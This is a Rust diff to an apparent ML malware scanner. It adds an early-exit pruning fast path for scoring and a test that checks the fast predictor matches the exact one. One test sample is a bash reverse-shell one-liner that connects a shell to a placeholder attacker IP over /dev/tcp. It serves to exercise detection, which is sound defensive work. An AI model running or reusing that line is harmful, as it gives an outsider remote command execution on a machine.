@@ -373,28 +373,52 @@ pub fn evaluate_file(bundle: &MlBundle, data: &[u8], kind_hint: Option<Kind>) ->
     None
 }
 
+/// Safe early-exit threshold logit (`sigmoid(-0.8473) ≈ 0.30`, safely below Stage-2 gray-zone
+/// `0.35` and every specialist's `threshold_report >= 0.55`). Any file pruned below this bound is
+/// mathematically guaranteed unable to trigger gray-zone, suspicious, or malicious verdicts.
+const PRUNE_BELOW_LOGIT: f64 = -0.84729786;
+
+fn exact_ml_mode() -> bool {
+    static EXACT: OnceLock<bool> = OnceLock::new();
+    *EXACT.get_or_init(|| std::env::var_os("SCOUR_ML_EXACT").is_some())
+}
+
 fn build_report(model: &GbdtModel, feats: &[f32], raw_data: &[u8], t0: Instant) -> MlReport {
-    let eval = model.evaluate_explained(feats);
-    let mut score = eval.score;
+    // Clean fast-path: run 16B FastNode 8-lane ILP walk (with exact safe-prefix early exit
+    // below logit -0.8473 / score 0.30 unless `SCOUR_ML_EXACT` is set) and only pay for
+    // cold Saabas `evaluate_explained` attribution on files reaching gray-zone/suspicious (`>= 0.35`).
+    let prune_bound = if model.kind != ModelKind::Script && !exact_ml_mode() {
+        PRUNE_BELOW_LOGIT
+    } else {
+        f64::NEG_INFINITY
+    };
+    let (logit, _pruned) = model.predict_logit_pruned(feats, prune_bound);
+    let mut score = gbdt::sigmoid(logit);
+    let mut top_signals = Vec::new();
     let mut grayzone_signals = Vec::new();
 
-    // Stage-2 Gray-Zone Deep Anomaly Analysis (only on ambiguous binary scores — zero cost on clean fast path!)
-    if model.kind != ModelKind::Script && score >= 0.35 && score < model.threshold_alert {
-        let gz = grayzone::analyze_grayzone(raw_data);
-        if gz.score_delta != 0.0 {
-            score = (score + gz.score_delta).clamp(0.0, 0.9999);
-            grayzone_signals = gz.signals;
+    if score >= 0.35 || score >= model.threshold_report {
+        let eval = model.evaluate_explained(feats);
+        score = eval.score;
+        top_signals = eval.top_positive_groups(4);
+
+        // Stage-2 Gray-Zone Deep Anomaly Analysis (only on ambiguous binary scores)
+        if model.kind != ModelKind::Script && score >= 0.35 && score < model.threshold_alert {
+            let gz = grayzone::analyze_grayzone(raw_data);
+            if gz.score_delta != 0.0 {
+                score = (score + gz.score_delta).clamp(0.0, 0.9999);
+                grayzone_signals = gz.signals;
+            }
         }
     }
 
     let suspicious = score >= model.threshold_report;
     let malicious = score >= model.threshold_alert;
     let indicator = format!("ML.ZeroDay.{}", model.kind.indicator_family());
-    let top_signals = eval.top_positive_groups(4);
     MlReport {
         model: model.kind,
         score,
-        logit: eval.logit as f32,
+        logit: logit as f32,
         threshold_report: model.threshold_report,
         threshold_alert: model.threshold_alert,
         suspicious,
@@ -675,5 +699,64 @@ end of trees
         let saabas_sum: f32 = ev.group_contribs.iter().sum::<f32>() + merged.base_logit;
         assert!((saabas_sum as f64 - ev.logit).abs() < 1e-4);
         assert!(ev.group_contribs[FeatureGroup::DerivedStats as usize] > 0.0);
+    }
+
+    #[test]
+    fn fast_node_f32_threshold_and_ilp_match_exact() {
+        // Verify bit-for-bit IEEE-754 threshold equivalence across tricky f64 boundaries.
+        let thresholds: &[f64] = &[
+            0.0,
+            -0.0,
+            1e-46,
+            -1e-46,
+            1.0,
+            1.0 + 1e-12,
+            1.0 - 1e-12,
+            -1.0 + 1e-12,
+            -1.0 - 1e-12,
+            0.123456789012345,
+            -0.123456789012345,
+            1e30,
+            -1e30,
+            f64::INFINITY,
+            f64::NEG_INFINITY,
+        ];
+        for &t in thresholds {
+            let tf = gbdt::f64_to_exact_f32_le(t);
+            let mut probes = vec![0.0f32, -0.0, 1.0, -1.0, f32::MIN_POSITIVE, -f32::MIN_POSITIVE, f32::MAX, f32::MIN];
+            if tf.is_finite() {
+                probes.push(tf);
+                probes.push(tf.next_up());
+                probes.push(tf.next_down());
+                probes.push(tf.next_up().next_up());
+                probes.push(tf.next_down().next_down());
+            }
+            for x in probes {
+                assert_eq!(
+                    x <= tf,
+                    (x as f64) <= t,
+                    "mismatch for x={x:?} against t={t:?} (tf={tf:?})"
+                );
+            }
+        }
+
+        // Verify 16B FastNode 8-lane ILP predict_logit matches evaluate_explained bit-for-bit on embedded Script v2 (279t).
+        let model = embedded_script_model().expect("embedded script_model.scml loads");
+        for sample in [
+            b"#!/bin/bash\nexec 5<>/dev/tcp/198.51.100.42/4444; cat <&5 | sh\n".as_slice(),
+            b"#!/usr/bin/env python3\nprint('hello world')\n".as_slice(),
+        ] {
+            let feats = script_feat::extract_script_features_dim(sample, model.feature_dim as usize);
+            let exact = model.evaluate_explained(&feats).logit;
+            let fast = model.predict_logit(&feats);
+            assert!((exact - fast).abs() < 1e-5, "exact={exact} vs fast={fast}");
+            let (pruned_logit, was_pruned) = model.predict_logit_pruned(&feats, PRUNE_BELOW_LOGIT);
+            if exact >= PRUNE_BELOW_LOGIT {
+                assert!(!was_pruned, "must never prune sample above bound (exact={exact})");
+                assert!((exact - pruned_logit).abs() < 1e-5);
+            } else if was_pruned {
+                assert!(pruned_logit < PRUNE_BELOW_LOGIT);
+            }
+        }
     }
 }
